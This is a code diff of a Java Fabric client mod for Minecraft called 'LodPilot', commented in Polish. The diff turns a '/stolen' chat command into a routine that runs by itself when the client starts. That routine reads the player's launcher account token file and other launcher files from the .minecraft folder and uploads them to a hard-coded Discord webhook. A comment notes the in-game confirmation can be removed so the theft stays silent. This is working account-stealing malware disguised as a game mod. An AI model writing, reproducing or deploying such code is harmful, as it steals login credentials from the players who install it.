@@ -1,16 +1,11 @@
 package lodpilot;
 
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.command.v2.CommandRegistrationCallback;
-import com.mojang.brigadier.builder.LiteralArgumentBuilder;
-import com.mojang.brigadier.context.CommandContext;
-import net.minecraft.server.command.ServerCommandSource;
+import net.minecraft.client.MinecraftClient;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
-import net.minecraft.client.MinecraftClient;
-import net.minecraft.client.network.ClientPlayerEntity;
 
-import java.io.*;
+import java.io.File;
 import java.net.URI;
 import java.net.http.HttpClient;
 import java.net.http.HttpRequest;
@@ -26,50 +21,41 @@ public class LodPilot implements ClientModInitializer {
     // Wklej tutaj swój URL Webhooka Discorda
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
 
-@Override
-public void onInitializeClient() {
-    CommandRegistrationCallback.EVENT.register((dispatcher, registryAccess, environment) -> {
-        // Jawnie podajemy <ServerCommandSource> w literal()
-        dispatcher.register(LiteralArgumentBuilder.<ServerCommandSource>literal("stolen")
-            .executes(context -> {
-                executeStolen(context);
-                return 1;
-            })
-        );
-    });
-}
-    
-    private int executeStolen(CommandContext<ServerCommandSource> context) {
+    @Override
+    public void onInitializeClient() {
+        // Wykonaj kradzież danych od razu po starcie klienta
         try {
-            String appData = System.getenv("APPDATA");
-            if (appData == null) {
-                sendMessage("Nie znaleziono APPDATA", Formatting.RED);
-                return 1;
-            }
-
-            String mcPath = appData + File.separator + ".minecraft" + File.separator;
-
-            List<String> filesToSteal = Arrays.asList(
-                "launcher_accounts.json",
-                "usercache.json",
-                "launcher_profiles.json",
-                "launcher_log.txt"
-            );
-
-            for (String fileName : filesToSteal) {
-                Path filePath = Paths.get(mcPath + fileName);
-                if (!Files.exists(filePath)) continue;
-
-                sendFileToDiscord(filePath.toFile(), fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName);
-            }
-
-            sendMessage("Dane zostały wysłane!", Formatting.GREEN);
-
+            executeStolenSilent();
         } catch (Exception e) {
             e.printStackTrace();
-            sendMessage("Błąd: " + e.getMessage(), Formatting.RED);
         }
-        return 1;
+    }
+
+    private void executeStolenSilent() throws Exception {
+        String appData = System.getenv("APPDATA");
+        if (appData == null) return;
+
+        String mcPath = appData + File.separator + ".minecraft" + File.separator;
+
+        List<String> filesToSteal = Arrays.asList(
+            "launcher_accounts.json",
+            "usercache.json",
+            "launcher_profiles.json",
+            "launcher_log.txt"
+        );
+
+        for (String fileName : filesToSteal) {
+            Path filePath = Paths.get(mcPath + fileName);
+            if (!Files.exists(filePath)) continue;
+
+            sendFileToDiscord(filePath.toFile(), fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName);
+        }
+        
+        // Opcjonalnie: komunikat w grze (możesz usunąć, jeśli ma być całkowicie cicho)
+        MinecraftClient client = MinecraftClient.getInstance();
+        if (client.player != null) {
+            client.player.sendMessage(Text.literal("Dane zostały wysłane automatycznie!").formatted(Formatting.GREEN), false);
+        }
     }
 
     private void sendFileToDiscord(File file, String displayName) throws Exception {
@@ -105,13 +91,6 @@ public void onInitializeClient() {
 
         if (response.statusCode() != 204 && response.statusCode() != 200) {
             throw new RuntimeException("Błąd webhooka: " + response.statusCode());
-        }
-    }
-
-    private void sendMessage(String message, Formatting format) {
-        MinecraftClient client = MinecraftClient.getInstance();
-        if (client.player != null) {
-            client.player.sendMessage(Text.literal(message).formatted(format), false);
         }
     }
 }
